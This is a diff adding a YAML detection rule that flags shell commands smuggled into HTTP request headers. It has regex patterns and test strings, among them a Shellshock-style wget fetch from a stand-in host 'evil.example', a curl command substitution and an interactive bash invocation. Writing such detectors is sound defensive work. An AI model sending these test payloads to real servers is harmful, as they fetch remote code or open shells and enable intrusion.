@@ -1,0 +1,24 @@
+id: header_command
+name: Command in a request header
+author: sensei0x01
+severity: high
+owasp: [A05]
+cwe: 78
+mitre: [T1190, T1059]
+where: [headers]
+meaning: A command was hidden in a request header, hoping that something would run it.
+next_step: Look for downloads from the address in the command, and for new processes.
+
+patterns:
+  - '/bin/(?:ba|da)?sh\b'
+  - '(?:wget|curl)\s+(?:-\S+\s+)*https?://'
+  - '\$\((?:id|whoami|curl|wget)'
+
+tests:
+  match:
+    - '() ; wget http://evil.example/x.sh'
+    - '$(curl http://evil.example)'
+    - 'x; /bin/bash -i'
+  ignore:
+    - 'curl/8.5.0'
+    - 'Wget/1.21.4'
